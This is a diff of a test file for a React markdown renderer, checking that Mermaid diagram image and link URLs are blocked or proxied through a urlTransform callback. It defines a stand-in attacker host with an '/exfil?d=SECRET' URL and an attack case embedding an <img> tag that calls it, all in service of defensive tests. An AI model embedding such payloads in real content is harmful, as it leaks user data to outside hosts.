@@ -3,6 +3,7 @@ import { render, waitFor } from "@testing-library/react";
 import { harden } from "rehype-harden";
 import { beforeAll, beforeEach, describe, expect, it, vi } from "vitest";
 import { defaultRehypePlugins, Streamdown } from "../index";
+import type { UrlTransform } from "../lib/markdown";
 import { createUrlResolver, getUrlPolicy } from "../lib/mermaid/harden";
 import { renderMermaidSvg } from "../lib/mermaid/render";
 import { sanitizeMermaidSource } from "../lib/mermaid/sanitize-source";
@@ -14,6 +15,7 @@ import {
 } from "./mermaid-test-utils";
 
 const ATTACKER = "https://attacker.example";
+const REMOTE_IMAGE = `${ATTACKER}/image.png`;
 const SECRET = `${ATTACKER}/exfil?d=SECRET`;
 const CDN_IMAGE = "https://cdn.example.com/chart.png";
 const TIMEOUT = 30_000;
@@ -57,6 +59,78 @@ describe("getUrlPolicy", () => {
 
   it("ignores disabled entries", () => {
     expect(getUrlPolicy([[harden, false]] as never)).toBeUndefined();
+  });
+});
+
+describe("Mermaid urlTransform", () => {
+  it.each([
+    null,
+    undefined,
+    "",
+  ])("blocks callback result %j before render and in SVG", async (result) => {
+    const urlTransform = vi.fn(() => result);
+    const policy = getUrlPolicy(
+      Object.values(defaultRehypePlugins),
+      urlTransform
+    );
+    expect(policy).toBeDefined();
+    const renderSvg = vi.fn().mockResolvedValue({
+      svg: `<svg><image href="${REMOTE_IMAGE}"/><a href="${REMOTE_IMAGE}"><text>Open</text></a></svg>`,
+    });
+    const plugin: DiagramPlugin = {
+      name: "mermaid",
+      type: "diagram",
+      language: "mermaid",
+      getMermaid: () => ({ initialize: vi.fn(), render: renderSvg }),
+    };
+    const svg = await renderMermaidSvg({
+      chart: `flowchart TD\nA@{ img: "${REMOTE_IMAGE}" }`,
+      plugin,
+      urlPolicy: policy,
+    });
+    expect(renderSvg).toHaveBeenCalledWith(
+      expect.any(String),
+      "flowchart TD\nA"
+    );
+    expect(svg).not.toContain(ATTACKER);
+    expect(svg).toContain("Open");
+    expect(urlTransform).toHaveBeenCalledWith(
+      REMOTE_IMAGE,
+      "src",
+      expect.objectContaining({ tagName: "img" })
+    );
+    expect(urlTransform).toHaveBeenCalledWith(
+      REMOTE_IMAGE,
+      "href",
+      expect.objectContaining({ tagName: "a" })
+    );
+  });
+
+  it("proxies images before render without proxying the result a second time", () => {
+    const urlTransform = vi.fn(
+      (url: string) => `/proxy?url=${encodeURIComponent(url)}`
+    );
+    const policy = getUrlPolicy(undefined, urlTransform);
+    expect(policy).toBeDefined();
+    const resolve = createUrlResolver(policy ?? { hardenOptions: [] });
+    const proxy = `/proxy?url=${encodeURIComponent(REMOTE_IMAGE)}`;
+    expect(sanitizeMermaidSource(`A@{ img: "${REMOTE_IMAGE}" }`, resolve)).toBe(
+      `A@{ img: "${proxy}" }`
+    );
+    expect(
+      sanitizeMermaidSvg(`<svg><image href="${proxy}"/></svg>`, resolve)
+    ).toContain(`href="${proxy}"`);
+    expect(urlTransform).toHaveBeenCalledTimes(1);
+  });
+
+  it("applies harden restrictions before the callback, as Markdown does", () => {
+    const urlTransform = vi.fn((url: string) => url);
+    const policy = getUrlPolicy(pluginsWith(restricted) as never, urlTransform);
+    const resolve = createUrlResolver(policy ?? { hardenOptions: [] });
+    expect(resolve.image(REMOTE_IMAGE)).toBeNull();
+    expect(urlTransform).not.toHaveBeenCalled();
+    expect(resolve.image(CDN_IMAGE)).toBe(CDN_IMAGE);
+    expect(urlTransform).toHaveBeenCalledOnce();
   });
 });
 
@@ -306,7 +380,11 @@ describe("Mermaid rendering with a restrictive harden config", () => {
 
   const renderDiagram = async (
     chart: string,
-    options: { rehypePlugins?: unknown[]; unsafe?: boolean } = {}
+    options: {
+      rehypePlugins?: unknown[];
+      unsafe?: boolean;
+      urlTransform?: UrlTransform;
+    } = {}
   ) => {
     const view = render(
       <Streamdown
@@ -316,6 +394,7 @@ describe("Mermaid rendering with a restrictive harden config", () => {
         rehypePlugins={
           (options.rehypePlugins ?? pluginsWith(restricted)) as never
         }
+        urlTransform={options.urlTransform}
       >
         {`\`\`\`mermaid\n${chart}\n\`\`\``}
       </Streamdown>
@@ -326,6 +405,60 @@ describe("Mermaid rendering with a restrictive harden config", () => {
     );
     return view;
   };
+
+  it(
+    "blocks image requests with urlTransform alone and default plugins",
+    async () => {
+      const { container } = await renderDiagram(
+        `flowchart TD\nA@{ img: "${REMOTE_IMAGE}", label: "Chart", h: 60 }\nA --> B`,
+        {
+          rehypePlugins: Object.values(defaultRehypePlugins),
+          urlTransform: () => null,
+        }
+      );
+      expect(referencesAttacker(container)).toBe(false);
+      expect(tracker.read()).not.toContain("attacker.example");
+    },
+    TIMEOUT
+  );
+
+  it(
+    "rerenders an existing diagram when only the callback changes",
+    async () => {
+      const plugin = createMermaidPlugin();
+      const children = `\`\`\`mermaid\nflowchart TD\nA@{ img: "${CDN_IMAGE}", label: "Chart", h: 60 }\n\`\`\``;
+      const view = render(
+        <Streamdown
+          mode="static"
+          plugins={{ mermaid: plugin }}
+          urlTransform={(url) => url}
+        >
+          {children}
+        </Streamdown>
+      );
+      await waitFor(
+        () => expect(view.container.querySelector("image")).not.toBeNull(),
+        { timeout: TIMEOUT }
+      );
+      view.rerender(
+        <Streamdown
+          mode="static"
+          plugins={{ mermaid: plugin }}
+          urlTransform={() => null}
+        >
+          {children}
+        </Streamdown>
+      );
+      await waitFor(
+        () => {
+          expect(view.container.querySelector(MERMAID_SVG)).not.toBeNull();
+          expect(view.container.querySelector("image")).toBeNull();
+        },
+        { timeout: TIMEOUT }
+      );
+    },
+    TIMEOUT
+  );
 
   const attacks = {
     "an image in an HTML label": `flowchart TD\n  A["<img src='${SECRET}'>"] --> B[Done]`,
